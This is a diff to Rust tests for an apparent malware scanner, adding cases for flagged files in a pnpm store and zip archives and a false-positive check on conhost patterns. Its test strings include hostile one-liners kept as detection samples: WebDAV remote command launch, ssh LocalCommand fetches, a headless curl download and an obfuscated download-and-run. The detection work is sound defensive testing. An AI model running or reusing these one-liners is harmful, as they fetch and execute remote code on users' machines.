@@ -79,6 +79,17 @@ fn hash_list_match_in_a_package_folder_is_only_suspicious() {
     std::fs::create_dir_all(d.join("node_modules/lib")).unwrap();
     std::fs::write(d.join("node_modules/lib/x.min.js"), BAD).unwrap();
     assert_eq!(run(&d, &sigs(None), None, &HashSet::new()), [t("suspicious", "Test-Bad", "node_modules/lib/x.min.js")]);
+    // pnpm's content-addressed store holds the same libraries under hash names
+    let d = tmp();
+    std::fs::create_dir_all(d.join("pnpm/store/v3/files/04")).unwrap();
+    std::fs::write(d.join("pnpm/store/v3/files/04/d691"), BAD).unwrap();
+    assert_eq!(run(&d, &sigs(None), None, &HashSet::new()), [t("suspicious", "Test-Bad", "pnpm/store/v3/files/04/d691")]);
+    // and inside an archive a package cache keeps (electron-builder's nsis.7z > elevate.exe)
+    let d = tmp();
+    std::fs::create_dir_all(d.join("node_modules")).unwrap();
+    std::fs::write(d.join("node_modules/tools.zip"), zip_bytes(&[("bad.bin", BAD)])).unwrap();
+    assert_eq!(run(&d, &sigs(None), None, &HashSet::new()), [t("suspicious", "Test-Bad", "node_modules/tools.zip > bad.bin")]);
+    assert_eq!(engine::clam_kind("YARA: DITEKSHEN_INDICATOR_TOOL_UAC_NSISUAC"), "suspicious");
 }
 
 #[test]
@@ -1900,6 +1911,7 @@ fn shortcut_and_oneliner_tricks_are_flagged() {
     assert!(hit(b"C:\\Windows\\System32\\winrm.cmd &s^tart \\\\lai.example.help@SSL\\webdav\\1.txt &call \\\\lai.example.help@SSL\\webdav\\49.cmd", "WebDAV"));
     assert!(hit(b"ssh.exe -q -o \"StrictHostKeyChecking=no\" -o \"PermitLocalCommand=yes\" -o \"LocalCommand=scp root@203.0.113.9:/s.html x\"", "ssh"));
     assert!(hit(b"conhost.exe --headless cmd /c cd /d %TEMP% & curl.exe -o t.tar.gz x", "hidden console"));
+    assert!(!hit(b"d=/--crashes-directory/i,p=/conhost\\.exe.+--headless/i", "hidden console"));
     // quote-split keywords are put back together, and that itself is a tell
     let c = b"-w 1 $a='https:';iw''r $a//x.example/gd/b4 -o $b\\PICT.pdf;s''ap''s $b\\PICT.pdf";
     assert!(hit(c, "Downloads and runs code") && hit(c, "Obfuscated"), "{:?}", crate::script::check(c));
